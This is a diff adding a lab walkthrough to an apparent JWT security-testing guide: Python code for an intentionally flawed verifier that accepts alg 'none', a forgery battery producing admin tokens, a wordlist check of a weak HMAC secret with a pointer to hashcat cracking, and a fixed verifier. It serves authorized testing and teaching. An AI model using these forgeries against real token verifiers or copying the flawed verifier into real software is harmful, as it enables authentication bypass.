@@ -1245,6 +1245,177 @@ Report hygiene:
 - Recommending "use a library" without naming the exact configuration change
   the failing verifier needs.
 
+## Worked walkthrough
+
+Authorized lab only: a tester-built local verifier with a known
+weak secret, exercised entirely on loopback. The goal is one
+complete pass — issue a token, then prove which forgeries the
+verifier wrongly accepts and which it correctly rejects.
+
+> [!NOTE]
+> Everything below is standard-library Python with lab-only
+> keys and marker claims. No real issuer, token, or account is
+> involved, and nothing leaves the test machine.
+
+### Step 1 — Build the lab verifier
+
+Save as `lab_jwt.py`. It issues an HS256 token for a lab user
+and verifies tokens the way a careless implementation might:
+it trusts the `alg` header enough to accept `none`, which is
+exactly the flaw the walkthrough demonstrates and then fixes.
+
+```python
+#!/usr/bin/env python3
+"""Lab JWT issuer/verifier: intentionally flawed, then fixed."""
+import base64
+import hashlib
+import hmac
+import json
+import sys
+import time
+
+SECRET = b"lab-secret-001"  # lab only; weak by design
+
+def b64url(data: bytes) -> str:
+    return base64.urlsafe_b64encode(data).rstrip(b"=").decode()
+
+def b64url_decode(text: str) -> bytes:
+    return base64.urlsafe_b64decode(text + "=" * (-len(text) % 4))
+
+def issue(sub: str, role: str) -> str:
+    header = {"alg": "HS256", "typ": "JWT"}
+    payload = {"iss": "lab-idp", "sub": sub, "role": role,
+               "exp": int(time.time()) + 3600}
+    signing = (b64url(json.dumps(header).encode()) + "." +
+               b64url(json.dumps(payload).encode()))
+    sig = hmac.new(SECRET, signing.encode(), hashlib.sha256).digest()
+    return signing + "." + b64url(sig)
+
+def verify_flawed(token: str) -> dict:
+    head_b64, payload_b64, sig_b64 = token.split(".")
+    header = json.loads(b64url_decode(head_b64))
+    if header.get("alg") == "none":
+        return json.loads(b64url_decode(payload_b64))  # the flaw
+    signing = f"{head_b64}.{payload_b64}"
+    expected = hmac.new(SECRET, signing.encode(),
+                        hashlib.sha256).digest()
+    if not hmac.compare_digest(expected, b64url_decode(sig_b64)):
+        raise ValueError("bad signature")
+    return json.loads(b64url_decode(payload_b64))
+
+def verify_fixed(token: str) -> dict:
+    head_b64, payload_b64, sig_b64 = token.split(".")
+    header = json.loads(b64url_decode(head_b64))
+    if header.get("alg") != "HS256":  # algorithm pinned by verifier
+        raise ValueError("unexpected alg")
+    signing = f"{head_b64}.{payload_b64}"
+    expected = hmac.new(SECRET, signing.encode(),
+                        hashlib.sha256).digest()
+    if not hmac.compare_digest(expected, b64url_decode(sig_b64)):
+        raise ValueError("bad signature")
+    claims = json.loads(b64url_decode(payload_b64))
+    if claims.get("iss") != "lab-idp" or claims.get("exp", 0) < time.time():
+        raise ValueError("bad iss/exp")
+    return claims
+
+if __name__ == "__main__":
+    token = issue("lab-user", "reader")
+    print("issued:", token)
+    print("flawed verifier:", verify_flawed(token))
+    print("fixed verifier:", verify_fixed(token))
+    sys.exit(0)
+```
+
+```bash
+python3 lab_jwt.py
+```
+
+### Step 2 — Forgery battery against the lab verifier
+
+Save as `forge_lab.py`. Each forgery carries a marker claim so
+acceptance is unambiguous in the output.
+
+```python
+#!/usr/bin/env python3
+"""Forgery battery against the lab verifier in lab_jwt.py."""
+import json
+
+from lab_jwt import b64url, issue, verify_fixed, verify_flawed
+
+def none_token(role: str) -> str:
+    header = {"alg": "none", "typ": "JWT"}
+    payload = {"iss": "lab-idp", "sub": "attacker",
+               "role": role, "marker": "CANARY-JWT-001"}
+    return (b64url(json.dumps(header).encode()) + "." +
+            b64url(json.dumps(payload).encode()) + ".")
+
+def tampered_token() -> str:
+    head, _payload, sig = issue("lab-user", "reader").split(".")
+    payload = {"iss": "lab-idp", "sub": "lab-user",
+               "role": "admin", "marker": "CANARY-JWT-002"}
+    return head + "." + b64url(json.dumps(payload).encode()) + "." + sig
+
+for name, token in [("none-alg admin", none_token("admin")),
+                    ("tampered role", tampered_token())]:
+    for label, verify in [("flawed", verify_flawed),
+                          ("fixed", verify_fixed)]:
+        try:
+            print(name, label, "ACCEPTED", verify(token))
+        except Exception as exc:  # rejection is the expected result
+            print(name, label, "rejected:", exc)
+```
+
+```bash
+python3 forge_lab.py
+```
+
+Expected result: the flawed verifier accepts the `none` token
+with the marker claim — the confirmed finding — while both
+verifiers reject the tampered token, and the fixed verifier
+rejects both forgeries. That contrast is the evidence: same
+tokens, same secret, only the algorithm-pinning check differs.
+
+### Step 3 — Weak-secret check, bounded
+
+The lab secret is dictionary-weak by design. Demonstrate the
+class without touching any real token: confirm the issued
+token's signature verifies under a guessed secret from a tiny
+lab wordlist, using the same HMAC comparison as the verifier.
+
+```bash
+python3 - <<'EOF'
+from lab_jwt import issue, b64url_decode
+import hashlib, hmac
+token = issue("lab-user", "reader")
+head, payload, sig = token.split(".")
+for guess in [b"password", b"secret", b"lab-secret-001"]:
+    mac = hmac.new(guess, f"{head}.{payload}".encode(),
+                   hashlib.sha256).digest()
+    print(guess, hmac.compare_digest(mac, b64url_decode(sig)))
+EOF
+```
+
+Only the true lab secret matches. In a real assessment this
+step is the offline-cracking workflow (hashcat mode 16500)
+against a token the engagement authorises, with the wordlist
+and rules recorded — never against production tokens outside
+scope.
+
+### Step 4 — Judge and clean up
+
+| Observation | Judgement |
+|---|---|
+| `none` token accepted with marker claim | Algorithm-verification failure, critical class |
+| Tampered payload rejected by both verifiers | Signature check itself is sound |
+| Fixed verifier rejects both forgeries | Pinning `alg` + `iss`/`exp` closes the demonstrated hole |
+| Lab secret guessable from a tiny list | Key-entropy failure; rotate to a random ≥256-bit secret |
+
+Write Evidence -> Finding -> Path with the exact tokens
+(marker claims make them safe to include), then delete the lab
+scripts and tokens. Retest criterion for a real fix: the same
+battery, run against the patched verifier, rejects every
+forgery while legitimate tokens still verify.
+
 ## Self-check
 
 - [ ] Target, scope, permission, and test accounts recorded before testing.
@@ -1301,6 +1472,19 @@ Report hygiene:
   Signatures" issue), the mechanism reference for the all-zero ES256
   signature test.
   https://nvd.nist.gov/vuln/detail/CVE-2022-21449
+
+- RFC 9068 — JSON Web Token (JWT) Profile for OAuth 2.0 Access
+  Tokens. The `at+jwt` explicit-typing profile behind the
+  token-type confusion tests.
+  https://www.rfc-editor.org/rfc/rfc9068
+- OWASP Cheat Sheet Series — JSON Web Token Cheat Sheet.
+  Implementation guidance on algorithm pinning, storage, and
+  revocation trade-offs, complementing the Java-specific sheet.
+  https://cheatsheetseries.owasp.org/cheatsheets/JSON_Web_Token_Cheat_Sheet.html
+- OpenID Foundation — OpenID Connect Core 1.0. ID Token
+  validation rules (`iss`, `aud`, `exp`, nonce) that verifiers
+  under test are usually implementing.
+  https://openid.net/specs/openid-connect-core-1_0.html
 
 ---
 *Part of Muse-Red by adip (adiprmx) — the original library at github.com/adiprmx/Muse-Red. © 2026 adip, licensed under the Muse-Red License (MRL) v1.0.*
